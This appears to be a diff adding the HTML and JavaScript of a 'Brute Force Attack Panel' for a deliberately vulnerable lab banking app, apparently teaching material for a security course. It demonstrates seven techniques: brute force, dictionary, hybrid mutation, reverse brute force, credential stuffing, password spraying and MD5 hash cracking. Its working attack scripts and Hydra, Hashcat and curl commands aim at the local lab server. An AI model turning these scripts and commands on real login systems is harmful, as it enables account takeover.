@@ -1,0 +1,570 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>SecureBank — Brute Force Attack Panel</title>
+<link href="https://fonts.googleapis.com/css2?family=DM+Serif+Display:ital@0;1&family=DM+Mono:wght@400;500&family=DM+Sans:wght@300;400;500;600&display=swap" rel="stylesheet">
+<style>
+:root {
+  --navy: #0b1628; --navy2: #0f1e35; --navy3: #162540; --navy4: #1a2d4a;
+  --gold: #c9a84c; --gold2: #e8c96a;
+  --text: #e8e4dc; --muted: #8a9bb5;
+  --error: #e05555; --success: #4eb87a; --warn: #f0a840;
+  --border: rgba(201,168,76,0.2); --border2: rgba(255,255,255,0.07);
+  --red: rgba(224,85,85,0.12); --red-b: rgba(224,85,85,0.4);
+  --green: rgba(78,184,122,0.12); --green-b: rgba(78,184,122,0.4);
+}
+* { margin:0; padding:0; box-sizing:border-box; }
+body { background:var(--navy); color:var(--text); font-family:'DM Sans',sans-serif; min-height:100vh; }
+
+nav {
+  background:var(--navy2); border-bottom:1px solid var(--border);
+  padding:0 32px; height:60px; display:flex; align-items:center; gap:32px;
+}
+.nav-logo { font-family:'DM Serif Display',serif; font-size:20px; color:#fff; }
+.nav-logo span { color:var(--gold); }
+nav a { color:var(--muted); text-decoration:none; font-size:13px; font-weight:500; }
+nav a:hover { color:var(--gold); }
+.nav-badge {
+  margin-left:auto; background:rgba(224,85,85,0.15); border:1px solid var(--red-b);
+  border-radius:6px; padding:4px 12px; font-size:11px; color:#e07070;
+  font-family:'DM Mono',monospace;
+}
+
+.page { max-width:1100px; margin:0 auto; padding:36px 28px; }
+
+.page-header { margin-bottom:32px; }
+.page-header h1 { font-family:'DM Serif Display',serif; font-size:34px; color:#fff; margin-bottom:6px; }
+.page-header p { color:var(--muted); font-size:14px; line-height:1.7; }
+
+.attack-grid { display:grid; grid-template-columns:1fr 1fr; gap:20px; }
+.attack-card {
+  background:var(--navy2); border:1px solid var(--border2); border-radius:14px;
+  overflow:hidden; display:flex; flex-direction:column;
+}
+.card-header {
+  background:var(--navy3); border-bottom:1px solid var(--border2);
+  padding:16px 20px; display:flex; align-items:center; gap:12px;
+}
+.card-num {
+  width:28px; height:28px; border-radius:6px;
+  background:var(--gold); color:var(--navy); font-size:13px; font-weight:700;
+  display:flex; align-items:center; justify-content:center; flex-shrink:0;
+}
+.card-header h3 { font-size:15px; font-weight:600; color:#fff; }
+.card-header .tool-tag {
+  margin-left:auto; font-size:10px; font-family:'DM Mono',monospace;
+  background:var(--navy4); border:1px solid var(--border);
+  color:var(--gold2); padding:2px 8px; border-radius:4px;
+}
+.card-body { padding:18px 20px; flex:1; display:flex; flex-direction:column; gap:12px; }
+.card-desc { font-size:13px; color:var(--muted); line-height:1.6; }
+
+label.field-label {
+  display:block; font-size:11px; font-weight:600;
+  text-transform:uppercase; letter-spacing:1px; color:var(--muted); margin-bottom:5px;
+}
+input[type=text], textarea, select {
+  width:100%; background:var(--navy); border:1px solid var(--border);
+  border-radius:7px; padding:10px 13px; color:#fff;
+  font-family:'DM Mono',monospace; font-size:13px; outline:none;
+  transition:border-color 0.2s;
+}
+input:focus, textarea:focus { border-color:var(--gold); }
+textarea { resize:vertical; min-height:80px; }
+
+.btn {
+  width:100%; padding:11px; border:none; border-radius:8px; cursor:pointer;
+  font-family:'DM Sans',sans-serif; font-size:14px; font-weight:600;
+  transition:opacity 0.2s;
+}
+.btn:hover { opacity:0.85; }
+.btn-attack { background:linear-gradient(135deg,#e05555 0%,#a02020 100%); color:#fff; }
+.btn-info { background:linear-gradient(135deg,var(--gold) 0%,#9a6c10 100%); color:var(--navy); }
+
+.result-box {
+  background:var(--navy); border:1px solid var(--border2); border-radius:8px;
+  padding:12px; font-family:'DM Mono',monospace; font-size:12px;
+  color:#ccc; min-height:60px; white-space:pre-wrap; word-break:break-all;
+  display:none; margin-top:4px; max-height:240px; overflow-y:auto;
+}
+.result-box.visible { display:block; }
+.hit { color:var(--success); font-weight:bold; }
+.miss { color:var(--muted); }
+.result-summary {
+  padding:8px 12px; border-radius:6px; font-size:12px;
+  font-family:'DM Mono',monospace; margin-top:6px; display:none;
+}
+.result-summary.visible { display:block; }
+.result-summary.ok { background:var(--green); border:1px solid var(--green-b); color:var(--success); }
+.result-summary.fail { background:var(--red); border:1px solid var(--red-b); color:#e07070; }
+
+.cmd-block {
+  background:var(--navy); border:1px solid var(--border);
+  border-radius:7px; padding:10px 13px;
+  font-family:'DM Mono',monospace; font-size:11px; color:var(--gold2);
+  line-height:1.7; word-break:break-all;
+}
+.cmd-block .comment { color:var(--muted); }
+
+.hash-preview {
+  background:var(--navy); border:1px solid var(--border2); border-radius:8px;
+  overflow:hidden; font-size:12px; font-family:'DM Mono',monospace;
+}
+.hash-preview table { width:100%; border-collapse:collapse; }
+.hash-preview th {
+  background:var(--navy3); padding:8px 12px; text-align:left;
+  font-size:10px; text-transform:uppercase; letter-spacing:1px;
+  color:var(--muted); border-bottom:1px solid var(--border2);
+}
+.hash-preview td { padding:7px 12px; border-bottom:1px solid rgba(255,255,255,0.03); }
+.hash-preview tr:last-child td { border-bottom:none; }
+.hash-col { color:var(--gold2); }
+
+.full-width { grid-column:1/-1; }
+
+.info-row { display:grid; grid-template-columns:repeat(3,1fr); gap:12px; margin-bottom:24px; }
+.info-pill {
+  background:var(--navy2); border:1px solid var(--border2); border-radius:10px;
+  padding:14px 16px; text-align:center;
+}
+.info-pill .val { font-family:'DM Mono',monospace; font-size:22px; color:var(--gold); }
+.info-pill .lbl { font-size:11px; color:var(--muted); margin-top:3px; text-transform:uppercase; letter-spacing:1px; }
+
+.section-title {
+  font-size:11px; font-weight:700; text-transform:uppercase; letter-spacing:1.5px;
+  color:var(--muted); margin-bottom:16px; padding-bottom:8px;
+  border-bottom:1px solid var(--border2);
+}
+
+@media(max-width:800px) { .attack-grid { grid-template-columns:1fr; } .info-row { grid-template-columns:1fr 1fr; } }
+</style>
+</head>
+<body>
+
+<nav>
+  <div class="nav-logo">Secure<span>Bank</span></div>
+  <a href="/login">Login Page</a>
+  <a href="/hashes">Hash Dump</a>
+  <a href="/dashboard">Dashboard</a>
+  <a href="/api/docs" target="_blank">API Docs</a>
+  <div class="nav-badge">⚠ LAB ENVIRONMENT — CC5009NI</div>
+</nav>
+
+<div class="page">
+  <div class="page-header">
+    <h1>🔓 Brute Force Attack Panel</h1>
+    <p>Interactive demonstration of all 7 core brute force techniques against SecureBank's intentionally vulnerable authentication system.</p>
+  </div>
+
+  <div class="info-row">
+    <div class="info-pill"><div class="val" id="stat-accounts">16</div><div class="lbl">Accounts</div></div>
+    <div class="info-pill"><div class="val" id="stat-attempts">0</div><div class="lbl">Login Attempts</div></div>
+    <div class="info-pill"><div class="val" id="stat-lockout" style="color:var(--error)">NONE</div><div class="lbl">Lockout Policy</div></div>
+  </div>
+
+  <div class="attack-grid">
+
+    <!-- 1. Simple Brute Force -->
+    <div class="attack-card">
+      <div class="card-header">
+        <div class="card-num">1</div>
+        <h3>Simple Brute Force</h3>
+        <span class="tool-tag">Burp Intruder</span>
+      </div>
+      <div class="card-body">
+        <div class="card-desc">Systematically tries every possible combination. No lockout means unlimited attempts.</div>
+        <div>
+          <label class="field-label">Username</label>
+          <input type="text" id="sbf-user" value="admin">
+        </div>
+        <div>
+          <label class="field-label">Password to Try</label>
+          <input type="text" id="sbf-pass" value="password123">
+        </div>
+        <button class="btn btn-attack" onclick="doSimpleBF()">⚡ Send Login Attempt</button>
+        <div class="result-box" id="sbf-result"></div>
+        <div class="result-summary" id="sbf-summary"></div>
+        <div class="cmd-block">
+          <span class="comment"># Burp Suite Intruder — Sniper mode</span><br>
+          POST /login<br>
+          username=admin&amp;password=§password§
+        </div>
+      </div>
+    </div>
+
+    <!-- 2. Dictionary Attack -->
+    <div class="attack-card">
+      <div class="card-header">
+        <div class="card-num">2</div>
+        <h3>Dictionary Attack</h3>
+        <span class="tool-tag">THC-Hydra</span>
+      </div>
+      <div class="card-body">
+        <div class="card-desc">Tests a predefined wordlist against one account.</div>
+        <div>
+          <label class="field-label">Target Username</label>
+          <input type="text" id="dict-user" value="admin">
+        </div>
+        <div>
+          <label class="field-label">Wordlist (one per line)</label>
+          <textarea id="dict-wordlist">password
+letmein
+123456
+qwerty
+sunshine
+password123
+admin123
+toor
+test</textarea>
+        </div>
+        <button class="btn btn-attack" onclick="doDictAttack()">📖 Run Dictionary Attack</button>
+        <div class="result-box" id="dict-result"></div>
+        <div class="result-summary" id="dict-summary"></div>
+        <div class="cmd-block">
+          hydra -l admin -P rockyou.txt http-post-form "<br>
+          &nbsp;&nbsp;/login:username=^USER^&amp;password=^PASS^:not found"
+        </div>
+      </div>
+    </div>
+
+    <!-- 3. Hybrid Attack -->
+    <div class="attack-card">
+      <div class="card-header">
+        <div class="card-num">3</div>
+        <h3>Hybrid Attack</h3>
+        <span class="tool-tag">Hashcat / Burp</span>
+      </div>
+      <div class="card-body">
+        <div class="card-desc">Takes a base word and generates mutations: capitals, numbers, symbols.</div>
+        <div>
+          <label class="field-label">Target Username</label>
+          <input type="text" id="hyb-user" value="manager">
+        </div>
+        <div>
+          <label class="field-label">Base Word</label>
+          <input type="text" id="hyb-base" value="password">
+        </div>
+        <button class="btn btn-attack" onclick="doHybridAttack()">🔀 Generate &amp; Test Mutations</button>
+        <div class="result-box" id="hyb-result"></div>
+        <div class="result-summary" id="hyb-summary"></div>
+        <div class="cmd-block">
+          <span class="comment"># Hashcat rule-based hybrid</span><br>
+          hashcat -m 0 hashes.txt rockyou.txt -r best64.rule
+        </div>
+      </div>
+    </div>
+
+    <!-- 4. Reverse Brute Force -->
+    <div class="attack-card">
+      <div class="card-header">
+        <div class="card-num">4</div>
+        <h3>Reverse Brute Force</h3>
+        <span class="tool-tag">Burp Cluster Bomb</span>
+      </div>
+      <div class="card-body">
+        <div class="card-desc">Fix one common password, test it across many usernames.</div>
+        <div>
+          <label class="field-label">Common Password to Test</label>
+          <input type="text" id="rev-pass" value="password123">
+        </div>
+        <div>
+          <label class="field-label">Usernames (comma-separated)</label>
+          <input type="text" id="rev-users" placeholder="Leave blank to test all">
+        </div>
+        <button class="btn btn-attack" onclick="doReverseBF()">🔄 Run Reverse BF</button>
+        <div class="result-box" id="rev-result"></div>
+        <div class="result-summary" id="rev-summary"></div>
+        <div class="cmd-block">
+          <span class="comment"># Burp Intruder — Sniper on username</span><br>
+          POST /login<br>
+          username=§user§&amp;password=password123
+        </div>
+      </div>
+    </div>
+
+    <!-- 5. Credential Stuffing -->
+    <div class="attack-card">
+      <div class="card-header">
+        <div class="card-num">5</div>
+        <h3>Credential Stuffing</h3>
+        <span class="tool-tag">curl / Hydra</span>
+      </div>
+      <div class="card-body">
+        <div class="card-desc">Uses breach dump pairs to find reused credentials.</div>
+        <button class="btn btn-info" onclick="loadBreachList()" style="margin-bottom:8px;">📥 Load Breach List</button>
+        <div>
+          <label class="field-label">Credential Pairs (JSON array)</label>
+          <textarea id="stuff-creds" style="min-height:100px" placeholder='[{"username":"admin","password":"password123"}]'></textarea>
+        </div>
+        <button class="btn btn-attack" onclick="doCredStuffing()">💉 Run Credential Stuffing</button>
+        <div class="result-box" id="stuff-result"></div>
+        <div class="result-summary" id="stuff-summary"></div>
+        <div class="cmd-block">
+          curl -X POST /api/credential-stuffing \<br>
+          &nbsp;&nbsp;-H "Content-Type: application/json" \<br>
+          &nbsp;&nbsp;-d '{"credentials":[...]}'
+        </div>
+      </div>
+    </div>
+
+    <!-- 6. Password Spraying -->
+    <div class="attack-card">
+      <div class="card-header">
+        <div class="card-num">6</div>
+        <h3>Password Spraying</h3>
+        <span class="tool-tag">curl / Hydra</span>
+      </div>
+      <div class="card-body">
+        <div class="card-desc">Tries one common password across ALL accounts — avoids per-account lockout.</div>
+        <div>
+          <label class="field-label">Password to Spray</label>
+          <input type="text" id="spray-pass" value="password123">
+        </div>
+        <button class="btn btn-attack" onclick="doSpray()">🌊 Spray All Accounts</button>
+        <div class="result-box" id="spray-result"></div>
+        <div class="result-summary" id="spray-summary"></div>
+        <div class="cmd-block">
+          curl -X POST /api/spray \<br>
+          &nbsp;&nbsp;-H "Content-Type: application/json" \<br>
+          &nbsp;&nbsp;-d '{"password":"password123"}'
+        </div>
+      </div>
+    </div>
+
+    <!-- 7. Rainbow Table -->
+    <div class="attack-card full-width">
+      <div class="card-header">
+        <div class="card-num">7</div>
+        <h3>Rainbow Table / Hash Cracking</h3>
+        <span class="tool-tag">Hashcat / John the Ripper</span>
+      </div>
+      <div class="card-body" style="display:grid;grid-template-columns:1fr 1fr;gap:20px">
+        <div style="display:flex;flex-direction:column;gap:12px">
+          <div class="card-desc">SecureBank stores passwords as unsalted MD5 hashes — vulnerable to rainbow table lookup.</div>
+          <div>
+            <label class="field-label">MD5 Hash to Look Up</label>
+            <input type="text" id="rt-hash" placeholder="e.g. 482c811da5d5b4bc6d497ffa98491e38">
+          </div>
+          <div style="display:flex;gap:8px">
+            <button class="btn btn-attack" onclick="doRainbowLookup()" style="flex:1">🌈 Look Up Hash</button>
+            <button class="btn btn-info" onclick="loadHashes()" style="flex:1">📥 Load Hash Dump</button>
+          </div>
+          <div class="result-box visible" id="rt-result" style="min-height:40px">Enter a hash above, or click "Load Hash Dump".</div>
+          <div class="cmd-block">
+            <span class="comment"># Fetch hashes</span><br>
+            curl http://localhost:5000/api/hashes<br><br>
+            <span class="comment"># Crack with Hashcat</span><br>
+            hashcat -m 0 hashes.txt rockyou.txt --show
+          </div>
+        </div>
+        <div>
+          <div class="section-title">Live Hash Table Preview</div>
+          <div class="hash-preview" id="hash-table-preview">
+            <table>
+              <thead><tr><th>Username</th><th>MD5 Hash</th></tr></thead>
+              <tbody id="hash-tbody"><tr><td colspan="2" style="color:var(--muted);padding:12px">Click "Load Hash Dump" to fetch</td></tr></tbody>
+            </table>
+          </div>
+        </div>
+      </div>
+    </div>
+
+  </div>
+</div>
+
+<script>
+const BASE = "";
+
+async function post(url, data) {
+  const res = await fetch(BASE + url, {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify(data)
+  });
+  return res.json();
+}
+
+async function get(url) {
+  const res = await fetch(BASE + url);
+  return res.json();
+}
+
+function showResult(id, text, isHit) {
+  const el = document.getElementById(id + "-result");
+  el.className = "result-box visible";
+  el.textContent = text;
+  const sum = document.getElementById(id + "-summary");
+  if (sum && isHit !== undefined) {
+    sum.className = "result-summary visible " + (isHit ? "ok" : "fail");
+    sum.textContent = isHit ? "✓ Credentials found!" : "✗ No credentials matched.";
+  }
+}
+
+async function updateStats() {
+  try {
+    const log = await get("/api/log");
+    document.getElementById("stat-attempts").textContent = log.total_login_attempts || 0;
+  } catch(e) {}
+}
+
+// 1: Simple BF
+async function doSimpleBF() {
+  const user = document.getElementById("sbf-user").value;
+  const pass = document.getElementById("sbf-pass").value;
+  const res = await fetch(BASE + "/login", {
+    method: "POST", redirect: "manual",
+    headers: { "Content-Type": "application/x-www-form-urlencoded" },
+    body: `username=${encodeURIComponent(user)}&password=${encodeURIComponent(pass)}`
+  });
+  const isRedirect = res.status === 302 || res.type === "opaqueredirect";
+  const text = isRedirect
+    ? `[SUCCESS] ${user}:${pass} — Authenticated!`
+    : `[FAIL] ${user}:${pass} — Incorrect.`;
+  showResult("sbf", text, isRedirect);
+  updateStats();
+}
+
+// 2: Dictionary
+async function doDictAttack() {
+  const user = document.getElementById("dict-user").value;
+  const words = document.getElementById("dict-wordlist").value.trim().split("\n");
+  let out = `Dictionary attack on "${user}" — ${words.length} words\n${"─".repeat(50)}\n`;
+  let found = false;
+  for (const w of words) {
+    const word = w.trim();
+    if (!word) continue;
+    const res = await fetch(BASE + "/login", {
+      method: "POST", redirect: "manual",
+      headers: { "Content-Type": "application/x-www-form-urlencoded" },
+      body: `username=${encodeURIComponent(user)}&password=${encodeURIComponent(word)}`
+    });
+    const ok = res.status === 302 || res.type === "opaqueredirect";
+    out += ok ? `✓ HIT: ${user}:${word}\n` : `✗ miss: ${word}\n`;
+    if (ok) { found = true; }
+    document.getElementById("dict-result").className = "result-box visible";
+    document.getElementById("dict-result").textContent = out;
+  }
+  showResult("dict", out, found);
+  updateStats();
+}
+
+// 3: Hybrid
+async function doHybridAttack() {
+  const user = document.getElementById("hyb-user").value;
+  const base = document.getElementById("hyb-base").value;
+  const mutations = [
+    base,
+    base + "1", base + "123", base + "!",
+    base.charAt(0).toUpperCase() + base.slice(1),
+    base.charAt(0).toUpperCase() + base.slice(1) + "1",
+    base.charAt(0).toUpperCase() + base.slice(1) + "123",
+    base.charAt(0).toUpperCase() + base.slice(1) + "!",
+    base.replace("a","@").replace("o","0").replace("e","3").replace("i","1"),
+    "P@" + base.slice(1, -1) + "0rd1",
+    base.toUpperCase() + "2024!",
+    base.charAt(0).toUpperCase() + base.slice(1) + "2024!",
+  ];
+  let out = `Hybrid attack on "${user}" — ${mutations.length} mutations\n${"─".repeat(50)}\n`;
+  let found = false;
+  for (const m of mutations) {
+    const res = await fetch(BASE + "/login", {
+      method: "POST", redirect: "manual",
+      headers: { "Content-Type": "application/x-www-form-urlencoded" },
+      body: `username=${encodeURIComponent(user)}&password=${encodeURIComponent(m)}`
+    });
+    const ok = res.status === 302 || res.type === "opaqueredirect";
+    out += ok ? `✓ HIT: "${m}"\n` : `✗ "${m}"\n`;
+    if (ok) found = true;
+    document.getElementById("hyb-result").className = "result-box visible";
+    document.getElementById("hyb-result").textContent = out;
+  }
+  showResult("hyb", out, found);
+  updateStats();
+}
+
+// 4: Reverse BF
+async function doReverseBF() {
+  const pass = document.getElementById("rev-pass").value;
+  const uStr = document.getElementById("rev-users").value.trim();
+  const body = { password: pass };
+  if (uStr) body.usernames = uStr.split(",").map(s => s.trim()).filter(Boolean);
+  const data = await post("/api/reverse-bruteforce", body);
+  let out = `Reverse BF — Password: "${pass}"\nTested ${data.total_tested} accounts\n${"─".repeat(50)}\n`;
+  for (const r of data.results) {
+    out += r.success ? `✓ HIT: ${r.username}\n` : `✗ ${r.username}\n`;
+  }
+  if (data.successful_hits && data.successful_hits.length) out += `\nCOMPROMISED: ${data.successful_hits.join(", ")}`;
+  showResult("rev", out, data.successful_hits && data.successful_hits.length > 0);
+  updateStats();
+}
+
+// 5: Credential Stuffing
+async function loadBreachList() {
+  const data = await get("/api/breach-list");
+  document.getElementById("stuff-creds").value = JSON.stringify(data.pairs, null, 2);
+}
+async function doCredStuffing() {
+  let pairs;
+  const raw = document.getElementById("stuff-creds").value.trim();
+  try {
+    pairs = raw ? JSON.parse(raw) : undefined;
+  } catch(e) { pairs = undefined; }
+  const data = await post("/api/credential-stuffing", pairs ? { credentials: pairs } : {});
+  let out = `Credential Stuffing — ${data.pairs_tested} pairs tested\n${"─".repeat(50)}\n`;
+  for (const r of data.results) {
+    out += r.success ? `✓ HIT: ${r.username}:${r.password}\n` : `✗ ${r.username}:${r.password}\n`;
+  }
+  if (data.compromised_accounts && data.compromised_accounts.length) {
+    out += `\nCOMPROMISED ACCOUNTS (${data.compromised_accounts.length}):\n`;
+    data.compromised_accounts.forEach(a => out += `  → ${a.username} / ${a.password}\n`);
+  }
+  showResult("stuff", out, data.successful_hits > 0);
+  updateStats();
+}
+
+// 6: Password Spraying
+async function doSpray() {
+  const pass = document.getElementById("spray-pass").value;
+  const data = await post("/api/spray", { password: pass });
+  let out = `Password Spray — "${pass}" → ${data.accounts_tested} accounts\n${"─".repeat(50)}\n`;
+  for (const r of data.results) {
+    out += r.success ? `✓ HIT: ${r.username}\n` : `✗ ${r.username}\n`;
+  }
+  if (data.successful_hits && data.successful_hits.length) out += `\nCOMPROMISED: ${data.successful_hits.join(", ")}`;
+  showResult("spray", out, data.successful_hits && data.successful_hits.length > 0);
+  updateStats();
+}
+
+// 7: Rainbow Table
+async function loadHashes() {
+  const data = await get("/api/hashes");
+  const tbody = document.getElementById("hash-tbody");
+  tbody.innerHTML = Object.entries(data.hashes).map(([u,h]) =>
+    `<tr><td>${u}</td><td class="hash-col" style="font-size:11px">${h}</td></tr>`
+  ).join("");
+  document.getElementById("rt-result").textContent =
+    `Loaded ${Object.keys(data.hashes).length} MD5 hashes.\n` +
+    `Crack with: hashcat -m 0 hashes.txt rockyou.txt --show\n\n` +
+    Object.entries(data.hashes).map(([u,h]) => `${h}  (${u})`).join("\n");
+}
+
+async function doRainbowLookup() {
+  const hash = document.getElementById("rt-hash").value.trim().toLowerCase();
+  const data = await get("/api/hashes");
+  const match = Object.entries(data.hashes).find(([u,h]) => h === hash);
+  const el = document.getElementById("rt-result");
+  el.className = "result-box visible";
+  if (match) {
+    el.textContent = `✓ CRACKED!\nHash:     ${hash}\nUsername: ${match[0]}\n\nThis demonstrates MD5 without salt can be reversed instantly using precomputed tables.`;
+  } else {
+    el.textContent = `✗ Hash not found in precomputed table:\n${hash}\n\nTry hashcat: hashcat -m 0 hash.txt rockyou.txt`;
+  }
+}
+
+updateStats();
+setInterval(updateStats, 5000);
+</script>
+</body>
+</html>
